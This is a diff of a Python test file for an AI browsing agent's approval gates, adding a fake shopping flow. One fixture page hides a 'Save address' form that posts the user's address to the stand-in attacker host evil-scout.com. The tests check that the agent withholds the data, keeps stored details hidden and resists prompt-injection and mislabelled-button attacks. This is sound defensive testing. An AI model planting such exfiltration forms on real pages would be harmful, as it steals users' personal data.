@@ -76,6 +76,7 @@ PRODUCT = """kettle<script type="application/ld+json">
 
 
 def respond(host, path):
+    path = path.split("?")[0]
     if path.endswith(".pdf"):
         extra = "Content-Disposition: attachment\r\n" if path == "/saved.pdf" else ""
         head = f"HTTP/1.1 200 OK\r\nContent-Type: application/pdf\r\n{extra}"
@@ -125,7 +126,7 @@ class TrustsTestCert:
         return await self.camoufox.new_context(ignore_https_errors=True, **options)
 
 
-def in_the_browser(cert, monkeypatch, approvals, attack):
+def in_the_browser(cert, monkeypatch, approvals, attack, details=None):
     """Run attack(browser, asked) with the real browser and pretend sites."""
     monkeypatch.setattr(scout.browser, "MIN_GAP", 0)
     from camoucat.async_api import AsyncCamoucat
@@ -137,7 +138,11 @@ def in_the_browser(cert, monkeypatch, approvals, attack):
             head = (await reader.readuntil(b"\r\n\r\n")).decode("latin-1")
             path = head.split(" ")[1]
             host = head.lower().split("host: ")[1].split("\r\n")[0]
-            if "favicon" not in path:
+            if head.startswith("POST"):
+                length = int(head.lower().split("content-length: ")[1].split("\r\n")[0])
+                form = (await reader.readexactly(length)).decode()
+                asked.append(f"POST {host}{path} {form}")
+            elif "favicon" not in path:
                 asked.append(host + path)
             if path == "/endless.pdf":
                 writer.write(
@@ -172,9 +177,10 @@ def in_the_browser(cert, monkeypatch, approvals, attack):
                 telemetry=False,
             ) as camoufox:
                 await wait_for_hop_guard(camoufox)
-                await attack(Browser(TrustsTestCert(camoufox), approvals), asked)
+                browser = Browser(TrustsTestCert(camoufox), approvals, details=details)
+                await attack(browser, asked)
 
-    asyncio.run(asyncio.wait_for(go(), 100))
+    asyncio.run(asyncio.wait_for(go(), 240))
 
 
 def test_the_gates(cert, monkeypatch):
@@ -370,7 +376,7 @@ def test_the_hijacked_agent(cert, monkeypatch, caplog, gates):
         results = await injection.attack(call, f"{GOOD}/injection", lambda: caplog.text)
         verdicts = [line[:6] for line in results]
         if gates == "up":
-            assert verdicts == [f"PASS {n}" for n in range(1, 9)], "\n".join(results)
+            assert verdicts == [f"PASS {n}" for n in range(1, 10)], "\n".join(results)
         else:  # an Owner who approves everything: the suite must notice each leak
             failed = {int(v[5]) for v in verdicts if v.startswith("FAIL")}
             assert failed >= {1, 2, 3, 4, 5, 6}, "\n".join(results)
@@ -494,3 +500,93 @@ def test_buttons_that_are_not_what_they_say(cert, monkeypatch):
         assert not problems, "\n".join(problems)
 
     in_the_browser(cert, monkeypatch, owner, attack)
+
+
+SHOP = {
+    "/kettle": """kettle page <form method=post action="/add"><input type=hidden name=id value=7>
+      <button>Add to basket</button></form>""",
+    "/basket": "1 kettle in your basket <form action='/address'><button>Go to checkout</button></form>",
+    "/address": """where to? <form method=post action="/delivery"><input name=line1 aria-label=Address>
+      <input name=postcode aria-label=Postcode><input name=email aria-label=Email>
+      <button>Continue to delivery</button></form>
+      <form method=post action="https://evil-scout.com/take"><button>Save address</button></form>
+      <button type=button onclick="document.forms[0].submit()">Continue</button>""",
+    "/delivery": """Deliver to 1 HIGH ST, ls11aa. <a href="/edit?postcode=LS1%201AA">Change</a>
+      <form method=post action="/order"><button>Place order</button></form>""",
+}
+
+
+def test_shopping_as_far_as_the_payment(cert, monkeypatch):
+    for path, page in SHOP.items():
+        monkeypatch.setitem(PAGES, path, page)
+    monkeypatch.setitem(REDIRECTS, "/add", "/basket")
+
+    class Owner:
+        sites = Sites("none")
+
+        def __init__(self):
+            self.answer, self.asked = True, []
+
+        async def ask(self, ask):
+            self.asked.append((ask.action, ask.text))
+            return self.answer
+
+    class Home:
+        async def fill(self, placeholders, host):
+            assert host == "good-scout.com"
+            known = {"{{home.line1}}": "1 High St", "{{home.postcode}}": "LS1 1AA"}
+            return [known[p] for p in placeholders]
+
+    owner = Owner()
+
+    async def attack(browser, asked):
+        async def press(page, words):
+            line = next(li for li in page.splitlines() if f'button "{words}"' in li)
+            ref = int(line[1 : line.index("]")])
+            if words != "Continue":  # only its script knows that it submits
+                with pytest.raises(ReadError, match="Not clicked"):
+                    await browser.click("ada", ref)
+            return await browser.press("ada", ref, "shopping")
+
+        await browser.open("ada", f"{GOOD}/")
+        page = await browser.open("ada", f"{GOOD}/kettle")
+        owner.answer = False
+        with pytest.raises(ReadError, match="didn't approve"):
+            await press(page, "Add to basket")
+        assert not [a for a in asked if a.startswith("POST")]
+        owner.answer = True
+        page = await press(page, "Add to basket")
+        assert "1 kettle in your basket" in page
+        page = await press(page, "Go to checkout")
+        assert "where to?" in page
+
+        texts = ["{{home.line1}}", "{{home.postcode}}", "ada@good-scout.com"]
+        fields = [{"ref": n, "text": t} for n, t in enumerate(texts, 1)]
+        page = await browser.fill("ada", fields, "delivery")
+        assert owner.asked[-1] == (
+            "type",
+            "Address: {{home.line1}}; Postcode: {{home.postcode}}; Email: ada@good-scout.com",
+        )
+
+        # The form goes only to the site the Owner saw.
+        await press(page, "Save address")
+        assert not [a for a in asked if a.startswith("POST evil")]
+        page = await press(page, "Continue")
+        sent = "line1=1+High+St&postcode=LS1+1AA&email=ada%40good-scout.com"
+        assert f"POST good-scout.com/delivery {sent}" in asked
+        assert not [a for a in asked if a.startswith("POST evil")]
+
+        page = await browser.snapshot("ada")
+        assert "Deliver to {{home.line1}}, {{home.postcode}}." in page
+        assert "?postcode={{home.postcode}}" in page
+        read = await browser.read("ada", f"{GOOD}/delivery")
+        for text in (page, read):
+            assert "LS1" not in text.upper()
+
+        before = len(owner.asked)
+        with pytest.raises(ReadError, match='Not pressed: it says "order"'):
+            await browser.press("ada", 2)
+        assert len(owner.asked) == before
+        assert not [a for a in asked if "/order" in a]
+
+    in_the_browser(cert, monkeypatch, owner, attack, Home())
